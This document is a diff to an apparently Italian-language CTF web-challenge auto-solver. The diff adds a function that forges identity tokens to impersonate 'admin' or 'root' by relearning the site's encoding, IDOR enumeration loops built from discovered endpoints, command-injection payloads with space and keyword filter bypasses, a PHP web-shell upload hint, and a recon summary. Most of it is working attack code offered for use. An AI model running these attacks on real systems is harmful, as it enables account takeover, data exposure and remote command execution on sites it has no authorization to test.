@@ -2111,6 +2111,78 @@ def attack_idor(start, pages, got):
     return got
 
 
+def _post_nr(u, data, method="POST"):
+    """POST senza seguire i redirect -> (code, headers, body): serve a LEGGERE il
+    token/Location che il server mette nel 3xx dopo un invio."""
+    try:
+        body = urllib.parse.urlencode(data).encode() if isinstance(data, dict) else data
+        req = urllib.request.Request(u, data=body, method=method, headers={
+            "User-Agent": "cysec", "Content-Type": "application/x-www-form-urlencoded"})
+        try:
+            r = _NOREDIR.open(req, timeout=12)
+            return r.status, dict(r.headers), r.read().decode("utf-8", "replace")
+        except urllib.error.HTTPError as e:
+            return e.code, dict(e.headers), e.read().decode("utf-8", "replace")
+    except Exception as e:
+        return None, {}, str(e)
+
+
+# identita' bersaglio e codifiche candidate (impara DAL SITO quale usa, niente hardcode)
+_IDENT_TARGETS = ("admin", "administrator", "root", "superadmin", "admin'-- -")
+def _tok_encoders():
+    return (("plain", lambda s: s),
+            ("b64", lambda s: base64.b64encode(s.encode()).decode()),
+            ("b64url", lambda s: base64.urlsafe_b64encode(s.encode()).decode().rstrip("=")),
+            ("hex", lambda s: s.encode().hex()),
+            ("url", lambda s: urllib.parse.quote(s, safe="")))
+
+
+def attack_token_identity(start, inv, got):
+    """GENERALE: invia un SENTINEL nei campi di un form, guarda il token che il server
+    rimanda (Location del 3xx o link in pagina); se un parametro = f(sentinel) per una
+    codifica nota (plain/base64/hex/url), allora quel token E' la nostra identita':
+    lo ri-forgia ad admin/root con LA STESSA codifica e rilancia. Impara la codifica dal
+    sito, non la assume (PwChanger: token=base64(username) -> base64('admin'))."""
+    grab = _grab(got)
+    sent = _letters_cred()                           # marker unico di sole lettere
+    for f in inv["forms"]:
+        if not any(ty in ("text", "email", "search", "") for _, ty, _ in f["fields"]):
+            continue
+        data = {}
+        for n, ty, v in f["fields"]:
+            if ty in ("reset", "image", "file"):
+                continue
+            if ty in ("submit", "button"):
+                data[n] = v or "1"
+            elif ty in ("text", "email", "search", ""):
+                data[n] = sent
+            else:
+                data[n] = v
+        code, hh, bb = _post_nr(f["action"], data, method=f.get("method", "POST"))
+        targets = []
+        loc = hh.get("Location", "") if hasattr(hh, "get") else ""
+        if loc:
+            targets.append(urllib.parse.urljoin(f["action"], loc))
+        targets += [urllib.parse.urljoin(f["action"], m)
+                    for m in re.findall(r'(?:href|action)=["\']([^"\'#]+\?[^"\'#]+)["\']',
+                                        bb or "", re.I)]
+        for tu in dict.fromkeys(targets):
+            parts = urllib.parse.urlsplit(tu)
+            for k, val in urllib.parse.parse_qsl(parts.query):
+                enc = next((e for name, e in _tok_encoders() if e(sent) == val), None)
+                if not enc:
+                    continue                          # questo param non e' la nostra identita'
+                for who in _IDENT_TARGETS:            # e' identita' codificata: forgiala
+                    qd = dict(urllib.parse.parse_qsl(parts.query))
+                    qd[k] = enc(who)
+                    nu = parts._replace(query=urllib.parse.urlencode(qd)).geturl()
+                    _, _, b2, _ = http(nu, note=f"token {k}={who}")
+                    grab(b2 or "", f"token identity -> {who}")
+                    if got:
+                        return got
+    return got
+
+
 def _auto_solve(start, inv, pages, got):
     """Lancia gli attacchi per tecnica sull'inventario, si ferma alla prima flag."""
     vprint("-- Attacchi automatici (per tecnica, su tutti gli input) --")
@@ -2119,6 +2191,8 @@ def _auto_solve(start, inv, pages, got):
                      ("access control / elevazione", lambda: attack_elevate(start, inv, got)),
                      ("IDOR / enumerazione id (/api/note/<id>, /user/<id>, ...)",
                       lambda: attack_idor(start, pages, got)),
+                     ("token/identita' in URL (es. base64(username) -> admin)",
+                      lambda: attack_token_identity(start, inv, got)),
                      ("sessione firmata (Rack/Flask/Rails): cracca secret + forgia",
                       lambda: attack_signed_cookie(start, got)),
                      ("cookie numerico/timestamp -> 0 (sblocco)",
@@ -2973,14 +3047,34 @@ def _alternatives(url, inv, frags, cand=None, pages=None):
                      "scarica i .js linkati e leggili: la password/flag e' spesso li'"],
             "chrome": chrome})
 
-    alts.append({"t": "IDOR / API: id enumerabili (/api/note/<id>, /user/<id>)",
-        "term": [f"for i in $(seq 0 60); do curl -s '{base}api/note/'$i; done "
+    # endpoint id-based REALMENTE visti sul sito (no placeholder): /api/v1/order/3, ...
+    _idor_eps = []
+    for _p in pages:
+        for _m in re.findall(r'(?:href|src|action)=["\']([^"\'#]+)["\']', _p["body"], re.I):
+            _mu = urllib.parse.urljoin(_p["url"], _m)
+            if (urllib.parse.urlsplit(_mu).netloc == _sp.netloc
+                    and re.search(r'/\d+(?:$|[?/])', _mu)):
+                _idor_eps.append(re.sub(r'/\d+(?=$|[?/])', "/", _mu))   # <base>/<id>
+    _idor_eps = list(dict.fromkeys(_idor_eps))
+    if _idor_eps:                                    # usa il primo endpoint VERO trovato
+        _ep = _idor_eps[0].rstrip("/") + "/"
+        _term = [f"for i in $(seq 0 100); do curl -s '{_ep}'$i; done | grep -aoE 'flag\\{{[^}}]*\\}}'",
+                 "endpoint id-based trovati sul sito: " + ", ".join(e + "<id>" for e in _idor_eps[:5])]
+        _py = ["import urllib.request as U",
+               "for i in range(0, 120):",
+               f"    b = U.urlopen('{_ep}%d' % i).read().decode('utf-8','replace')",
+               "    if 'flag{' in b: print(i, b); break"]
+    else:
+        _term = [f"for i in $(seq 0 60); do curl -s '{base}api/note/'$i; done "
                  "| grep -aoE 'flag\\{[^}]*\\}'",
-                 f"prova anche:  {base}api/user/<id> , {base}note/<id> , {base}?id=<id>"],
-        "py": ["import urllib.request as U",
+                 f"prova:  {base}api/user/<id> , {base}note/<id> , {base}?id=<id>"]
+        _py = ["import urllib.request as U",
                "for i in range(0, 80):",
                f"    b = U.urlopen('{base}api/note/%d' % i).read().decode('utf-8','replace')",
-               "    if 'flag{' in b: print(b); break"],
+               "    if 'flag{' in b: print(b); break"]
+    alts.append({"t": "IDOR / API: id enumerabili"
+                 + (f"  (visti: {_idor_eps[0]}<id>)" if _idor_eps else " (/api/note/<id>, /user/<id>)"),
+        "term": _term, "py": _py,
         "run": lambda got: attack_idor(start, pages, got),
         "chrome": ["Network: guarda le chiamate /api/... e cambia l'id nell'URL"]})
 
@@ -3031,15 +3125,24 @@ def _alternatives(url, inv, frags, cand=None, pages=None):
         if hasfile:
             term.append(f"carica col campo '{hasfile}' una shell PHP (.php/.phtml) invece di un'immagine")
             chrome.append("prova a caricare un .php / .phtml al posto dell'immagine")
-        cmdf = next((n for n, ty, _ in f["fields"]
-                     if ty not in _SKIP_FIELD and _CMDI_FIELD.search(n)), None)
-        if cmdf:                                  # campo che esegue comandi (es. TIMP: cmd)
-            term.append(f"curl -s --data '{cmdf}=cat /flag.txt' '{f['action']}'   (command injection)")
-            term.append("se filtra SPAZI -> usa TAB:   --data-urlencode $'{0}=cat\\t/flag.txt'".format(cmdf))
+        # command injection: prova su OGNI campo testo (il nome non sempre lo rivela,
+        # es. 'username'); getflag/readflag inclusi perche' spesso la flag e' un eseguibile.
+        cmdf = (next((n for n, ty, _ in f["fields"]
+                      if ty not in _SKIP_FIELD and _CMDI_FIELD.search(n)), None)
+                or (visible[0] if visible else None))
+        if cmdf:
+            term.append(f"curl -s --data '{cmdf}=;cat /flag* 2>/dev/null;/getflag;/readflag' "
+                        f"'{f['action']}'   (command injection + getflag)")
+            term.append("se filtra SPAZI -> TAB/$IFS:   --data-urlencode $'{0}=cat\\t/flag.txt'"
+                        "   oppure   {0}=cat${{IFS}}/flag*".format(cmdf))
             term.append("se filtra la parola flag -> quote:   cat\\t/fl'a'g.txt   (la shell toglie gli apici)")
             term.append("se TRONCA l'output (es. 10 char) -> leggi a finestre:   "
-                        "cut\\t-c1-10\\t/fl'a'g.txt , poi -c11-20, -c21-30 ... e unisci")
-            chrome.append(f"Console:  $.post('{f['action']}',{{{cmdf}:\"cat /flag.txt\"}},r=>console.log(r))")
+                        "cut\\t-c1-10\\t/fl'a'g.txt , poi -c11-20 ... e unisci")
+            chrome.append(f"Console:  $.post('{f['action']}',{{{cmdf}:';/getflag'}},r=>console.log(r))")
+        # token/identita': se l'invio redirige a ...?token=base64(<quello-che-hai-messo>),
+        # riforgialo ad admin con la STESSA codifica (il solver lo prova gia' da solo).
+        term.append("se l'invio redirige a  ...?token=<base64/hex>  del tuo input -> "
+                    "ricodifica 'admin' allo stesso modo:  printf admin | base64  ->  &token=...")
         if not term:                              # form di solo invio (es. Gabibbo Says)
             term.append(f"curl -i -X {f['method']} '{f['action']}'   "
                         "(invia il form; aggiungi i dati chiesti dalla consegna, es. --data 'k=v')")
@@ -3057,6 +3160,7 @@ def _alternatives(url, inv, frags, cand=None, pages=None):
                      "term": term, "py": py, "chrome": chrome,
                      "run": lambda got: (attack_type_juggle(start, inv, got),
                                          attack_sqli(start, inv, got),
+                                         attack_token_identity(start, inv, got),
                                          attack_inject(inv, got),
                                          attack_login_flow(start, inv, got),
                                          attack_tamper(start, inv, got),
@@ -3297,7 +3401,7 @@ def t_auto(url=None, src=None):
     # non risolta -> SOLO il menu numerato guidato
     cand = list(dict.fromkeys(c for _, b in SEEN for c in _broad_flags(b)))
     alts = _alternatives(url, AUTHED or inv, frags, cand, pages)
-    _guided_menu(alts, "web")
+    _guided_menu(alts, "web", _recon_summary(url, AUTHED or inv, pages))
 
 
 def _solved_menu():
@@ -3324,11 +3428,58 @@ def _solved_menu():
             print(" scelta non valida")
 
 
-def _guided_menu(alts, mode):
+def _recon_summary(url, inv, pages):
+    """Cosa il solver HA DAVVERO trovato: orienta la scelta della pista. Niente di
+    hardcodato: tutto estratto dall'inventario/dalle pagine di QUESTO sito."""
+    L = []
+    h0 = next((p["headers"] for p in pages if p.get("headers")), {})
+    tech = " ".join(x for x in (h0.get("Server", ""), h0.get("X-Powered-By", "")) if x)
+    if tech:
+        L.append(f"  stack:     {tech}")
+    for f in inv["forms"][:4]:
+        fl = ", ".join(f"{n}:{ty}" for n, ty, _ in f["fields"] if n) or "(nessun campo)"
+        L.append(f"  form:      {f.get('method', 'GET')} {f['action']}   [{fl}]")
+    if inv["params"]:
+        L.append("  parametri: " + ", ".join(sorted({k for _, k in inv["params"]})))
+    for n, v in inv["cookies"]:
+        if _SESS_CK.match(n) or not v:
+            continue
+        extra = ""
+        if v.startswith("eyJ") and v.count(".") >= 2:
+            extra = "  <- JWT (forgia)"
+        else:
+            try:
+                d = base64.b64decode(v + "==").decode()
+                if d.isprintable() and d != v:
+                    extra = f"  <- base64: {d[:50]}"
+            except Exception:
+                pass
+        L.append(f"  cookie:    {n}={v[:36]}{extra}")
+    eps = set()
+    for p in pages:
+        for m in re.findall(r'(?:href|src|action)=["\']([^"\'#]+)["\']', p["body"], re.I):
+            mu = urllib.parse.urljoin(p["url"], m)
+            if (urllib.parse.urlsplit(mu).netloc == urllib.parse.urlsplit(url).netloc
+                    and re.search(r'(?i)(/api/|/admin|token=|[?&]id=|[?&]file=|[?&]page='
+                                  r'|\.git|/\w+/\d+(?:$|[?/]))', mu)):
+                eps.add(mu)
+    for u in sorted(eps)[:8]:
+        L.append(f"  endpoint:  {u}")
+    for u in list(SRC_FOUND)[:3]:
+        L.append(f"  SORGENTE:  {u}   (leggibile: sink/secret gia' analizzati)")
+    return L
+
+
+def _guided_menu(alts, mode, recon=None):
     """Stampa il menu numerato pulito e gestisce il loop di azioni (comune a web e
     hardening): numero=passi, t=comandi fatti, s=salva script, e=edita, r=pagine."""
     _box("Nessuna flag in automatico — scegli una pista",
          "il tool prova da solo (login incluso) e mostra solo le risposte utili")
+    if recon:
+        print("  REPERTI (cosa ho trovato su questo sito):")
+        for line in recon:
+            print(line)
+        print()
     for i, a in enumerate(alts, 1):
         tag = "" if a.get("run") else "   (solo passi manuali)"
         print(f"  {i:>2}. {a['t']}{tag}")
